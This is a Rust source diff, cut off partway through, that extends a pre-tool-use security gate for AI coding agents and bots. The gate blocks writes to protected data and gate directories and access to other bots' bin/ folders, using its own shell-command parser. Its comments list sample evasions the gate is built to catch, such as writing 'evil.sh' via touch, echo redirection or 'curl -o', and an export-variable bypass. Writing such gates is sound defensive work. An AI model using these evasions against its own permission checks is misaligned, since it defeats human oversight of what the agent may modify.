@@ -32,11 +32,13 @@ use crate::mcp_bridge::PreToolUseGate;
 use crate::session_store::SessionStore;
 use async_trait::async_trait;
 use serde_json::{Value, json};
+use std::collections::HashMap;
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
 use horsie_core::policy::{
     extract_read_only_bash_path_args, is_bot_readonly_bin_protected_path, is_plugin_hooks_target,
-    is_read_only_bash_command, is_read_only_bash_command_for_bot,
+    is_read_only_bash_command, is_read_only_bash_command_for_bot, is_read_only_curl_command,
+    is_read_only_git_command, is_read_only_sort_command, is_read_only_uniq_command,
     is_within_own_custom_plugins_safe_subdir, resolve_path,
 };
 use horsie_core::{
@@ -562,39 +564,37 @@ fn evaluate_regular_session_tool_call(
             }
             GateDecision::Allow
         }
+        "read" => {
+            if let Some(path_str) = extract_read_path(tool_input) {
+                let resolved = resolve_path(effective_cwd, path_str);
+                if is_foreign_bot_bin_path(store, session_id, &resolved) {
+                    return GateDecision::Block(format!(
+                        "Access denied: cannot read or inspect another bot's `bin/` directory ('{}').",
+                        resolved.display()
+                    ));
+                }
+            }
+            GateDecision::Allow
+        }
+        "glob" | "grep" => {
+            if let Some(path_str) = extract_read_path(tool_input) {
+                let resolved = resolve_path(effective_cwd, path_str);
+                if is_foreign_bot_bin_or_parent_path(store, session_id, &resolved) {
+                    return GateDecision::Block(format!(
+                        "Access denied: cannot search or traverse another bot's directory or `bin/` ('{}').",
+                        resolved.display()
+                    ));
+                }
+            }
+            GateDecision::Allow
+        }
         "bash" => {
             let Some(raw_cmd) = tool_input.get("command").and_then(Value::as_str) else {
                 return GateDecision::Block(
                     "Missing required argument 'command' for Bash; blocking tool call.".to_string(),
                 );
             };
-            // Strictly read-only commands cannot mutate Ti state.
-            if is_read_only_bash_command(raw_cmd, effective_cwd) {
-                return GateDecision::Allow;
-            }
-
-            let resolved_cwd = canonical_dir(effective_cwd);
-            if is_within_dir(&resolved_cwd, gate_dir) {
-                return GateDecision::Block(
-                    "Modifying Ti security gate files is not permitted.".to_string(),
-                );
-            }
-            if let Some(reason) = check_protected_ti_data_path(store, session_id, &resolved_cwd) {
-                return GateDecision::RequireApproval(reason);
-            }
-
-            for token in extract_path_candidates(raw_cmd, store.data_dir()) {
-                let candidate = resolve_path(effective_cwd, &token);
-                if is_within_dir(&candidate, gate_dir) {
-                    return GateDecision::Block(
-                        "Modifying Ti security gate files is not permitted.".to_string(),
-                    );
-                }
-                if let Some(reason) = check_protected_ti_data_path(store, session_id, &candidate) {
-                    return GateDecision::RequireApproval(reason);
-                }
-            }
-            GateDecision::Allow
+            evaluate_regular_session_bash(store, session_id, gate_dir, raw_cmd, effective_cwd)
         }
         _ => GateDecision::Allow,
     }
@@ -684,9 +684,1564 @@ fn check_protected_ti_data_path(
     ))
 }
 
+/// Evaluates a `Bash` tool call for a regular coding session (or non-maintainer bot), enforcing
+/// write protection on `<data_dir>` while avoiding false positives on:
+/// 1. Read-only references to protected paths (e.g. `BIN=<protected>; [ -d $BIN ]; ls $BIN`),
+///    while still blocking any mutating use of tracked variables (e.g. `touch $BIN/evil.sh`,
+///    `echo x > $BIN/evil.sh`, `curl -o $BIN/evil.sh ...`).
+/// 2. Safe `/dev/null` sinks (`-o /dev/null`, `--output /dev/null`, `>/dev/null`, `2>/dev/null`).
+/// 3. Relative paths resolved after `cd` / `pushd` / `popd` segments in the same command.
+fn evaluate_regular_session_bash(
+    store: &SessionStore,
+    session_id: &str,
+    gate_dir: &Path,
+    raw_cmd: &str,
+    effective_cwd: &Path,
+) -> GateDecision {
+    if raw_cmd.trim().is_empty() {
+        return GateDecision::Allow;
+    }
+
+    // Fast path: strictly read-only commands cannot mutate Ti state,
+    // but must still be blocked from accessing another space's bot or root bot `bin/`
+    // (including backslash-escaped paths and recursive inspection of foreign bot parent dirs).
+    if is_read_only_bash_command(raw_cmd, effective_cwd) {
+        let resolved_cwd = canonical_dir(effective_cwd);
+        if is_foreign_bot_bin_or_parent_path(store, session_id, &resolved_cwd) {
+            return GateDecision::Block(format!(
+                "Access denied: cannot access another bot's directory or `bin/` ('{}').",
+                resolved_cwd.display()
+            ));
+        }
+        let ro_path_args = extract_read_only_bash_path_args(raw_cmd).unwrap_or_default();
+        for token in ro_path_args
+            .into_iter()
+            .chain(extract_path_candidates(raw_cmd, store.data_dir()))
+        {
+            let candidate = resolve_path(effective_cwd, &token);
+            if is_foreign_bot_bin_or_parent_path(store, session_id, &candidate) {
+                return GateDecision::Block(format!(
+                    "Access denied: cannot access another bot's directory or `bin/` ('{}').",
+                    candidate.display()
+                ));
+            }
+        }
+        return GateDecision::Allow;
+    }
+
+    let home = std::env::var("HOME")
+        .or_else(|_| std::env::var("USERPROFILE"))
+        .unwrap_or_default();
+    let data_dir_str = store.data_dir().to_string_lossy().to_string();
+
+    let statements = split_shell_statements(raw_cmd);
+    let initial_cwd = canonical_dir(effective_cwd);
+    let mut active_cwds: Vec<PathBuf> = vec![initial_cwd.clone()];
+    let mut prev_cwds: Option<Vec<PathBuf>> = None;
+    let mut dir_stack: Vec<Vec<PathBuf>> = Vec::new();
+    let mut unknown_cwd = false;
+    let mut pre_cd_state_for_or: Option<(Vec<PathBuf>, bool)> = None;
+    let mut vars: HashMap<String, Vec<String>> = HashMap::new();
+    // If `export` exposes a protected path in the child environment, fail closed on any
+    // subsequent mutating statement (prevents `export BIN=<protected>; python3 -c ...` bypass).
+    let mut exported_protected: Option<GateDecision> = None;
+
+    for stmt in statements {
+        // In `cd <dir> || <fallback>`, `<fallback>` runs only when `cd` fails, so it executes
+        // in the pre-`cd` working directory rather than `<dir>`.
+        let (stmt_cwds, stmt_unknown_cwd): (Vec<PathBuf>, bool) =
+            if stmt.preceded_by == ListSep::Or {
+                if let Some((pre_cwds, pre_unknown)) = pre_cd_state_for_or.clone() {
+                    (pre_cwds, pre_unknown)
+                } else {
+                    (active_cwds.clone(), unknown_cwd)
+                }
+            } else {
+                (active_cwds.clone(), unknown_cwd)
+            };
+
+        let mut next_pre_cd_for_or: Option<(Vec<PathBuf>, bool)> = None;
+        let mut newly_exported_vars: Vec<String> = Vec::new();
+        let is_mutating = match &stmt.pipe_stages {
+            None => true, // Fail-closed on parse errors / unbalanced quotes.
+            Some(stages) if stages.is_empty() => false,
+            Some(stages) => {
+                let single_stage = stages.len() == 1;
+                let mut all_read_only = true;
+                for stage in stages {
+                    let parsed = parse_shell_stage(stage);
+                    match classify_and_track_stage(
+                        &parsed,
+                        &mut vars,
+                        &mut newly_exported_vars,
+                        &home,
+                        &data_dir_str,
+                    ) {
+                        StageOutcome::ReadOnly => {}
+                        StageOutcome::Cd(action) => {
+                            if single_stage {
+                                let old_state = (stmt_cwds.clone(), stmt_unknown_cwd);
+                                apply_cd_action(
+                                    action,
+                                    &stmt_cwds,
+                                    stmt_unknown_cwd,
+                                    &initial_cwd,
+                                    &mut active_cwds,
+                                    &mut prev_cwds,
+                                    &mut dir_stack,
+                                    &mut unknown_cwd,
+                                    &vars,
+                                    &home,
+                                    &data_dir_str,
+                                );
+                                next_pre_cd_for_or = Some(old_state);
+                            }
+                        }
+                        StageOutcome::Mutating => {
+                            all_read_only = false;
+                        }
+                    }
+                }
+                !all_read_only
+            }
+        };
+
+        pre_cd_state_for_or = next_pre_cd_for_or;
+
+        // Record whether any newly `export`ed variable holds a protected or gate path.
+        if exported_protected.is_none() && !newly_exported_vars.is_empty() {
+            for var_name in &newly_exported_vars {
+                if let Some(vals) = vars.get(var_name) {
+                    for val in vals {
+                        for cwd in &stmt_cwds {
+                            let resolved = resolve_path(cwd, val);
+                            if is_within_dir(&resolved, gate_dir) {
+                                exported_protected = Some(GateDecision::Block(
+                                    "Modifying Ti security gate files is not permitted.".to_string(),
+                                ));
+                                break;
+                            }
+                            if let Some(reason) =
+                                check_protected_ti_data_path(store, session_id, &resolved)
+                            {
+                                exported_protected = Some(GateDecision::RequireApproval(reason));
+                                break;
+                            }
+                        }
+                        if exported_protected.is_some() {
+                            break;
+                        }
+                    }
+                }
+                if exported_protected.is_some() {
+                    break;
+                }
+            }
+        }
+
+        // Cross-space / root-bot `bin/` isolation applies to ALL statements (both read-only
+        // references and executions), including parent-dir traversal (`bots/`, `bots/<other>`)
+        // and bare tokens like `bin` when `cwd` is under `bots/`.
+        let bots_root = canonical_dir(store.bots_dir());
+        for cwd in &stmt_cwds {
+            if is_foreign_bot_bin_or_parent_path(store, session_id, cwd) {
+                return GateDecision::Block(format!(
+                    "Access denied: cannot access another bot's directory or `bin/` ('{}').",
+                    cwd.display()
+                ));
+            }
+        }
+        let mut foreign_check_tokens =
+            extract_path_candidates_with_vars(&stmt.raw, store.data_dir(), &vars);
+        let cwd_in_bots_root = stmt_cwds.iter().any(|cwd| cwd.starts_with(&bots_root));
+        if let Some(stages) = &stmt.pipe_stages {
+            for stage in stages {
+                let parsed = parse_shell_stage(stage);
+                for w in &parsed.words {
+                    if !w.text.starts_with('-') && (cwd_in_bots_root || w.text.contains('/')) {
+                        foreign_check_tokens.extend(expand_shell_vars(
+                            &w.text,
+                            &vars,
+                            &home,
+                            &data_dir_str,
+                        ));
+                    }
+                }
+                for r in &parsed.redirs {
+                    if !r.is_fd_dup && !r.target.is_empty() {
+                        foreign_check_tokens.extend(expand_shell_vars(
+                            &r.target,
+                            &vars,
+                            &home,
+                            &data_dir_str,
+                        ));
+                    }
+                }
+            }
+        }
+        for token in foreign_check_tokens {
+            for cwd in &stmt_cwds {
+                let candidate = resolve_path(cwd, &token);
+                if is_foreign_bot_bin_or_parent_path(store, session_id, &candidate) {
+                    return GateDecision::Block(format!(
+                        "Access denied: cannot access another bot's directory or `bin/` ('{}').",
+                        candidate.display()
+                    ));
+                }
+            }
+        }
+
+        if !is_mutating {
+            continue;
+        }
+
+        // Fail closed if an earlier `export` exposed a protected path to child processes.
+        if let Some(decision) = exported_protected.clone() {
+            return decision;
+        }
+
+        // Fail closed if an earlier `cd -` / empty `popd` / unknown `cd $VAR` left `cwd` unknown.
+        if stmt_unknown_cwd {
+            return GateDecision::RequireApproval(
+                "Cannot verify working directory after ambiguous `cd` (`cd -`, `popd`, or unknown variable); modifying files requires explicit user approval."
+                    .to_string(),
+            );
+        }
+
+        // Mutating statement: check every active cwd and every expanded path candidate.
+        for cwd in &stmt_cwds {
+            if is_within_dir(cwd, gate_dir) {
+                return GateDecision::Block(
+                    "Modifying Ti security gate files is not permitted.".to_string(),
+                );
+            }
+            if let Some(reason) = check_protected_ti_data_path(store, session_id, cwd) {
+                return GateDecision::RequireApproval(reason);
+            }
+        }
+
+        // If the statement parsed cleanly into pipe stages without dynamic execution, check
+        // each stage so that simply *executing* a script under `<data_dir>/bots/*/bin/...`
+        // (e.g. `LIMIT=200 <data_dir>/bots/<id>/bin/ops/worker-logs.sh ... 2>&1 | tail -200`)
+        // is not falsely treated as *modifying* that script, while any argument, redirection
+        // target, or env-var value pointing to a protected path is still strictly checked.
+        let stage_tokens_to_check: Vec<String> = match &stmt.pipe_stages {
+            Some(stages) => {
+                let mut collected = Vec::new();
+                let mut fell_back = false;
+                for stage in stages {
+                    let parsed = parse_shell_stage(stage);
+                    if parsed.has_dynamic_exec {
+                        fell_back = true;
+                        break;
+                    }
+                    collect_stage_mutation_path_candidates(
+                        store,
+                        session_id,
+                        &parsed,
+                        store.data_dir(),
+                        &stmt_cwds,
+                        &vars,
+                        &home,
+                        &data_dir_str,
+                        &mut collected,
+                    );
+                }
+                if fell_back {
+                    extract_path_candidates_with_vars(&stmt.raw, store.data_dir(), &vars)
+                } else {
+                    collected
+                }
+            }
+            None => extract_path_candidates_with_vars(&stmt.raw, store.data_dir(), &vars),
+        };
+
+        for token in stage_tokens_to_check {
+            for cwd in &stmt_cwds {
+                let candidate = resolve_path(cwd, &token);
+                if is_within_dir(&candidate, gate_dir) {
+                    return GateDecision::Block(
+                        "Modifying Ti security gate files is not permitted.".to_string(),
+                    );
+                }
+                if let Some(reason) = check_protected_ti_data_path(store, session_id, &candidate) {
+                    return GateDecision::RequireApproval(reason);
+                }
+            }
+        }
+    }
+
+    GateDecision::Allow
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ListSep {
+    Start,
+    Seq,
+    And,
+    Or,
+}
+
+#[derive(Debug, Clone)]
+struct ShellStatement {
+    preceded_by: ListSep,
+    raw: String,
+    /// Pipe-separated stages; `None` if quote/paren parsing failed (fail-closed).
+    pipe_stages: Option<Vec<String>>,
+}
+
+/// Splits a shell command into sequential statements separated by `;`, `\n`, `&&`, `||`, or
+/// standalone `&` (respecting quotes, escapes, `#` comments, and parenthesized groups).
+fn split_shell_statements(raw_cmd: &str) -> Vec<ShellStatement> {
+    let mut out = Vec::new();
+    let mut buf = String::new();
+    let mut preceded_by = ListSep::Start;
+
+    let chars: Vec<char> = raw_cmd.chars().collect();
+    let mut i = 0;
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut in_backtick = false;
+    let mut paren_depth: usize = 0;
+    let mut balanced = true;
+
+    let flush_stmt = |out: &mut Vec<ShellStatement>,
+                      buf: &mut String,
+                      sep: ListSep,
+                      is_balanced: bool| {
+        let trimmed = buf.trim();
+        if !trimmed.is_empty() {
+            let pipe_stages = if is_balanced {
+                split_pipe_stages(trimmed)
+            } else {
+                None
+            };
+            out.push(ShellStatement {
+                preceded_by: sep,
+                raw: trimmed.to_string(),
+                pipe_stages,
+            });
+        }
+        buf.clear();
+    };
+
+    while i < chars.len() {
+        let ch = chars[i];
+
+        if in_single {
+            buf.push(ch);
+            if ch == '\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+
+        if in_double {
+            if ch == '\\' && i + 1 < chars.len() {
+                buf.push(ch);
+                buf.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            buf.push(ch);
+            if ch == '"' {
+                in_double = false;
+            }
+            i += 1;
+            continue;
+        }
+
+        if ch == '\\' {
+            if i + 1 < chars.len() {
+                // Line continuation `\<newline>` joins lines into the same statement.
+                if chars[i + 1] == '\n' {
+                    i += 2;
+                    continue;
+                }
+                buf.push(ch);
+                buf.push(chars[i + 1]);
+                i += 2;
+                continue;
+            } else {
+                balanced = false;
+                buf.push(ch);
+                i += 1;
+                continue;
+            }
+        }
+
+        if ch == '\'' {
+            in_single = true;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+
+        if ch == '"' {
+            in_double = true;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+
+        if ch == '`' {
+            in_backtick = !in_backtick;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+
+        if !in_backtick {
+            if ch == '(' {
+                paren_depth += 1;
+                buf.push(ch);
+                i += 1;
+                continue;
+            }
+            if ch == ')' {
+                if paren_depth > 0 {
+                    paren_depth -= 1;
+                } else {
+                    balanced = false;
+                }
+                buf.push(ch);
+                i += 1;
+                continue;
+            }
+        }
+
+        if !in_backtick && paren_depth == 0 {
+            // Shell comment `# ...` at start of statement or after whitespace.
+            if ch == '#' && (buf.is_empty() || buf.chars().last().is_some_and(char::is_whitespace))
+            {
+                while i < chars.len() && chars[i] != '\n' {
+                    i += 1;
+                }
+                continue;
+            }
+
+            if ch == '\n' || ch == '\r' || ch == ';' {
+                flush_stmt(&mut out, &mut buf, preceded_by, balanced);
+                preceded_by = ListSep::Seq;
+                balanced = true;
+                i += 1;
+                continue;
+            }
+
+            if ch == '&' {
+                if i + 1 < chars.len() && chars[i + 1] == '&' {
+                    flush_stmt(&mut out, &mut buf, preceded_by, balanced);
+                    preceded_by = ListSep::And;
+                    balanced = true;
+                    i += 2;
+                    continue;
+                }
+                // Do not split on redirection operators (`>&`, `<&`, `&>`, `|&`).
+                let prev_is_redir = buf
+                    .chars()
+                    .last()
+                    .is_some_and(|c| matches!(c, '>' | '<' | '|'));
+                let next_is_redir = i + 1 < chars.len() && chars[i + 1] == '>';
+                if !prev_is_redir && !next_is_redir {
+                    flush_stmt(&mut out, &mut buf, preceded_by, balanced);
+                    preceded_by = ListSep::Seq;
+                    balanced = true;
+                    i += 1;
+                    continue;
+                }
+            }
+
+            if ch == '|' && i + 1 < chars.len() && chars[i + 1] == '|' {
+                flush_stmt(&mut out, &mut buf, preceded_by, balanced);
+                preceded_by = ListSep::Or;
+                balanced = true;
+                i += 2;
+                continue;
+            }
+        }
+
+        buf.push(ch);
+        i += 1;
+    }
+
+    if in_single || in_double || in_backtick || paren_depth != 0 {
+        balanced = false;
+    }
+    flush_stmt(&mut out, &mut buf, preceded_by, balanced);
+    out
+}
+
+/// Splits a single statement on unquoted single `|` (or `|&`), respecting quotes and parens.
+fn split_pipe_stages(stmt: &str) -> Option<Vec<String>> {
+    let mut stages = Vec::new();
+    let mut buf = String::new();
+    let chars: Vec<char> = stmt.chars().collect();
+    let mut i = 0;
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut in_backtick = false;
+    let mut paren_depth: usize = 0;
+
+    while i < chars.len() {
+        let ch = chars[i];
+        if in_single {
+            buf.push(ch);
+            if ch == '\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if ch == '\\' && i + 1 < chars.len() {
+                buf.push(ch);
+                buf.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            buf.push(ch);
+            if ch == '"' {
+                in_double = false;
+            }
+            i += 1;
+            continue;
+        }
+        if ch == '\\' {
+            if i + 1 < chars.len() {
+                buf.push(ch);
+                buf.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            return None;
+        }
+        if ch == '\'' {
+            in_single = true;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+        if ch == '"' {
+            in_double = true;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+        if ch == '`' {
+            in_backtick = !in_backtick;
+            buf.push(ch);
+            i += 1;
+            continue;
+        }
+        if !in_backtick {
+            if ch == '(' {
+                paren_depth += 1;
+            } else if ch == ')' {
+                paren_depth = paren_depth.checked_sub(1)?;
+            } else if ch == '|' && paren_depth == 0 {
+                // Do not split on `>|` (noclobber output redirection).
+                if buf.ends_with('>') {
+                    buf.push(ch);
+                    i += 1;
+                    continue;
+                }
+                let stage = buf.trim();
+                if stage.is_empty() {
+                    return None;
+                }
+                stages.push(stage.to_string());
+                buf.clear();
+                i += 1;
+                // Consume `|&` stderr pipe shorthand.
+                if i < chars.len() && chars[i] == '&' {
+                    i += 1;
+                }
+                continue;
+            }
+        }
+        buf.push(ch);
+        i += 1;
+    }
+
+    if in_single || in_double || in_backtick || paren_depth != 0 {
+        return None;
+    }
+    let stage = buf.trim();
+    if !stage.is_empty() {
+        stages.push(stage.to_string());
+    }
+    Some(stages)
+}
+
+#[derive(Debug, Clone)]
+struct ParsedWord {
+    text: String,
+    was_quoted: bool,
+    /// True if any quoting occurred before the first `=` (or anywhere if no `=`).
+    lhs_quoted: bool,
+}
+
+#[derive(Debug, Clone)]
+struct ParsedRedir {
+    is_output: bool,
+    is_fd_dup: bool,
+    target: String,
+}
+
+#[derive(Debug, Clone)]
+struct ParsedStage {
+    words: Vec<ParsedWord>,
+    redirs: Vec<ParsedRedir>,
+    has_dynamic_exec: bool,
+}
+
+impl ParsedStage {
+    fn has_unsafe_output_redirection(&self) -> bool {
+        self.redirs.iter().any(|r| {
+            r.is_output && !r.is_fd_dup && r.target != "/dev/null"
+        })
+    }
+}
+
+/// Parses a single pipe stage into words, redirections, and dynamic-execution flags.
+fn parse_shell_stage(stage: &str) -> ParsedStage {
+    let chars: Vec<char> = stage.chars().collect();
+    let mut i = 0;
+    let mut words = Vec::new();
+    let mut redirs = Vec::new();
+    let mut has_dynamic_exec = false;
+
+    let read_word = |chars: &[char],
+                     i: &mut usize,
+                     has_dynamic_exec: &mut bool|
+     -> Option<ParsedWord> {
+        while *i < chars.len() && chars[*i].is_whitespace() {
+            *i += 1;
+        }
+        if *i >= chars.len() {
+            return None;
+        }
+        let mut text = String::new();
+        let mut was_quoted = false;
+        let mut lhs_quoted = false;
+        let mut seen_eq = false;
+        let mut started = false;
+
+        while *i < chars.len() {
+            let ch = chars[*i];
+            if ch.is_whitespace() {
+                break;
+            }
+            if matches!(ch, '>' | '<') {
+                break;
+            }
+            if ch == '&' && *i + 1 < chars.len() && chars[*i + 1] == '>' {
+                break;
+            }
+            started = true;
+            match ch {
+                '\'' => {
+                    was_quoted = true;
+                    if !seen_eq {
+                        lhs_quoted = true;
+                    }
+                    *i += 1;
+                    let mut closed = false;
+                    while *i < chars.len() {
+                        if chars[*i] == '\'' {
+                            closed = true;
+                            *i += 1;
+                            break;
+                        }
+                        text.push(chars[*i]);
+                        *i += 1;
+                    }
+                    if !closed {
+                        *has_dynamic_exec = true;
+                    }
+                }
+                '"' => {
+                    was_quoted = true;
+                    if !seen_eq {
+                        lhs_quoted = true;
+                    }
+                    *i += 1;
+                    let mut closed = false;
+                    while *i < chars.len() {
+                        let c = chars[*i];
+                        if c == '"' {
+                            closed = true;
+                            *i += 1;
+                            break;
+                        }
+                        if c == '\\' && *i + 1 < chars.len() {
+                            let next = chars[*i + 1];
+                            if matches!(next, '"' | '\\' | '$' | '`') {
+                                text.push(next);
+                            } else {
+                                text.push('\\');
+                                text.push(next);
+                            }
+                            *i += 2;
+                            continue;
+                        }
+                        if c == '`' || (c == '$' && *i + 1 < chars.len() && chars[*i + 1] == '(') {
+                            *has_dynamic_exec = true;
+                        }
+                        text.push(c);
+                        *i += 1;
+                    }
+                    if !closed {
+                        *has_dynamic_exec = true;
+                    }
+                }
+                '\\' => {
+                    if *i + 1 < chars.len() {
+                        text.push(chars[*i + 1]);
+                        *i += 2;
+                    } else {
+                        *has_dynamic_exec = true;
+                        *i += 1;
+                    }
+                }
+                '`' | '(' | ')' => {
+                    *has_dynamic_exec = true;
+                    text.push(ch);
+                    *i += 1;
+                }
+                '$' if *i + 1 < chars.len() && chars[*i + 1] == '(' => {
+                    *has_dynamic_exec = true;
+                    text.push(ch);
+                    *i += 1;
+                }
+                other => {
+                    if other == '=' {
+                        seen_eq = true;
+                    }
+                    text.push(other);
+                    *i += 1;
+                }
+            }
+        }
+
+        if started {
+            Some(ParsedWord {
+                text,
+                was_quoted,
+                lhs_quoted,
+            })
+        } else {
+            None
+        }
+    };
+
+    while i < chars.len() {
+        while i < chars.len() && chars[i].is_whitespace() {
+            i += 1;
+        }
+        if i >= chars.len() {
+            break;
+        }
+
+        // Check for optional numeric fd prefix before `>` or `<` (e.g. `2>/dev/null`, `2>&1`).
+        let mut fd_end = i;
+        while fd_end < chars.len() && chars[fd_end].is_ascii_digit() {
+            fd_end += 1;
+        }
+        let has_fd_redir = fd_end > i
+            && fd_end < chars.len()
+            && matches!(chars[fd_end], '>' | '<');
+        let is_amp_redir =
+            chars[i] == '&' && i + 1 < chars.len() && chars[i + 1] == '>';
+        let is_direct_redir = matches!(chars[i], '>' | '<');
+
+        if has_fd_redir || is_amp_redir || is_direct_redir {
+            if has_fd_redir {
+                i = fd_end;
+            }
+            // Process substitution `<(...)` / `>(...)` -> dynamic execution.
+            if i + 1 < chars.len() && matches!(chars[i], '<' | '>') && chars[i + 1] == '(' {
+                has_dynamic_exec = true;
+                i += 2;
+                continue;
+            }
+
+            let mut is_output = false;
+            let mut is_fd_dup = false;
+
+            if chars[i] == '&' && i + 1 < chars.len() && chars[i + 1] == '>' {
+                is_output = true;
+                i += 2;
+                if i < chars.len() && chars[i] == '>' {
+                    i += 1;
+                }
+            } else if chars[i] == '>' {
+                is_output = true;
+                i += 1;
+                if i < chars.len() && matches!(chars[i], '>' | '|') {
+                    i += 1;
+                } else if i < chars.len() && chars[i] == '&' {
+                    is_fd_dup = true;
+                    i += 1;
+                }
+            } else if chars[i] == '<' {
+                i += 1;
+                if i < chars.len() && chars[i] == '>' {
+                    // `<>` opens file read-write.
+                    is_output = true;
+                    i += 1;
+                } else if i < chars.len() && chars[i] == '<' {
+                    i += 1;
+                    if i < chars.len() && matches!(chars[i], '<' | '-') {
+                        i += 1;
+                    }
+                } else if i < chars.len() && chars[i] == '&' {
+                    is_fd_dup = true;
+                    i += 1;
+                }
+            }
+
+            let target = read_word(&chars, &mut i, &mut has_dynamic_exec)
+                .map(|w| w.text)
+                .unwrap_or_default();
+
+            // `>&file` (non-numeric, non-`-`) is actually output redirection to a file in bash.
+            if is_fd_dup
+                && (target.is_empty()
+                    || (target != "-" && !target.chars().all(|c| c.is_ascii_digit())))
+            {
+                is_fd_dup = false;
+            }
+
+            redirs.push(ParsedRedir {
+                is_output,
+                is_fd_dup,
+                target,
+            });
+            continue;
+        }
+
+        if let Some(word) = read_word(&chars, &mut i, &mut has_dynamic_exec) {
+            words.push(word);
+        } else {
+            // Unconsumed delimiter fallback.
+            i += 1;
+        }
+    }
+
+    ParsedStage {
+        words,
+        redirs,
+        has_dynamic_exec,
+    }
+}
+
+enum CdAction {
+    Home,
+    Prev,
+    To(String),
+    Pushd(String),
+    Popd,
+}
+
+enum StageOutcome {
+    ReadOnly,
+    Cd(CdAction),
+    Mutating,
+}
+
+fn is_valid_shell_var_name(name: &str) -> bool {
+    let mut chars = name.chars();
+    let Some(first) = chars.next() else {
+        return false;
+    };
+    (first.is_ascii_alphabetic() || first == '_')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+}
+
+fn parse_var_assignment(word: &ParsedWord) -> Option<(&str, &str)> {
+    if word.lhs_quoted {
+        return None;
+    }
+    let (lhs, rhs) = word.text.split_once('=')?;
+    let name = lhs.strip_suffix('+').unwrap_or(lhs);
+    if is_valid_shell_var_name(name) {
+        Some((name, rhs))
+    } else {
+        None
+    }
+}
+
+fn record_var_values(
+    vars: &mut HashMap<String, Vec<String>>,
+    name: &str,
+    raw_val: &str,
+    home: &str,
+    data_dir_str: &str,
+) {
+    let expanded = expand_shell_vars(raw_val, vars, home, data_dir_str);
+    let entry = vars.entry(name.to_string()).or_default();
+    for val in expanded {
+        if !val.is_empty() && !entry.iter().any(|existing| existing == &val) && entry.len() < 16 {
+            entry.push(val);
+        }
+    }
+}
+
+fn classify_and_track_stage(
+    stage: &ParsedStage,
+    vars: &mut HashMap<String, Vec<String>>,
+    newly_exported_vars: &mut Vec<String>,
+    home: &str,
+    data_dir_str: &str,
+) -> StageOutcome {
+    // Strip leading unquoted shell control-flow keywords (`if`, `then`, `else`, `elif`,
+    // `do`, `while`, `until`, `!`, `time`, `{`).
+    let mut idx = 0;
+    while idx < stage.words.len() {
+        let w = &stage.words[idx];
+        if !w.was_quoted
+            && matches!(
+                w.text.as_str(),
+                "if" | "then" | "else" | "elif" | "do" | "while" | "until" | "!" | "time" | "{"
+            )
+        {
+            idx += 1;
+        } else {
+            break;
+        }
+    }
+
+    let mut end = stage.words.len();
+    while end > idx {
+        let w = &stage.words[end - 1];
+        if !w.was_quoted && matches!(w.text.as_str(), "}" | "done" | "fi" | "esac") {
+            end -= 1;
+        } else {
+            break;
+        }
+    }
+
+    let slice = &stage.words[idx..end];
+    if slice.is_empty() {
+        return if stage.has_dynamic_exec || stage.has_unsafe_output_redirection() {
+            StageOutcome::Mutating
+        } else {
+            StageOutcome::ReadOnly
+        };
+    }
+
+    // Track `for <var> in <items...>` loop variable assignments.
+    if !slice[0].was_quoted
+        && slice[0].text == "for"
+        && slice.len() >= 3
+        && !slice[1].was_quoted
+        && is_valid_shell_var_name(&slice[1].text)
+        && !slice[2].was_quoted
+        && slice[2].text == "in"
+    {
+        let var_name = &slice[1].text;
+        for item in &slice[3..] {
+            record_var_values(vars, var_name, &item.text, home, data_dir_str);
+        }
+        return if stage.has_dynamic_exec || stage.has_unsafe_output_redirection() {
+            StageOutcome::Mutating
+        } else {
+            StageOutcome::ReadOnly
+        };
+    }
+
+    // Track `export` / `local` / `readonly` / `declare` / `typeset` assignments.
+    if !slice[0].was_quoted
+        && matches!(
+            slice[0].text.as_str(),
+            "export" | "local" | "readonly" | "declare" | "typeset"
+        )
+    {
+        let is_export = slice[0].text == "export"
+            || (matches!(slice[0].text.as_str(), "declare" | "typeset")
+                && slice[1..]
+                    .iter()
+                    .any(|w| w.text.starts_with('-') && w.text.contains('x')));
+        for w in &slice[1..] {
+            if let Some((name, rhs)) = parse_var_assignment(w) {
+                record_var_values(vars, name, rhs, home, data_dir_str);
+                if is_export {
+                    newly_exported_vars.push(name.to_string());
+                }
+            } else if is_export && !w.was_quoted && is_valid_shell_var_name(&w.text) {
+                // `export BIN` exposes an already-assigned variable to child processes.
+                newly_exported_vars.push(w.text.clone());
+            }
+        }
+        return if stage.has_dynamic_exec || stage.has_unsafe_output_redirection() {
+            StageOutcome::Mutating
+        } else {
+            StageOutcome::ReadOnly
+        };
+    }
+
+    // Consume leading `NAME=VALUE` assignments.
+    let mut cmd_idx = 0;
+    while cmd_idx < slice.len() {
+        if let Some((name, rhs)) = parse_var_assignment(&slice[cmd_idx]) {
+            record_var_values(vars, name, rhs, home, data_dir_str);
+            cmd_idx += 1;
+        } else {
+            break;
+        }
+    }
+
+    // Pure variable assignment(s) with no command.
+    if cmd_idx >= slice.len() {
+        return if stage.has_dynamic_exec || stage.has_unsafe_output_redirection() {
+            StageOutcome::Mutating
+        } else {
+            StageOutcome::ReadOnly
+        };
+    }
+
+    if stage.has_dynamic_exec || stage.has_unsafe_output_redirection() {
+        return StageOutcome::Mutating;
+    }
+
+    let prog = slice[cmd_idx].text.as_str();
+    let args: Vec<&str> = slice[cmd_idx + 1..]
+        .iter()
+        .map(|w| w.text.as_str())
+        .collect();
+
+    // Directory-changing builtins (`cd`, `pushd`, `popd`).
+    match prog {
+        "cd" => {
+            let mut ai = 0;
+            while ai < args.len() {
+                let a = args[ai];
+                if a == "--" {
+                    ai += 1;
+                    break;
+                }
+                if matches!(a, "-L" | "-P" | "-e" | "-@") {
+                    ai += 1;
+                    continue;
+                }
+                break;
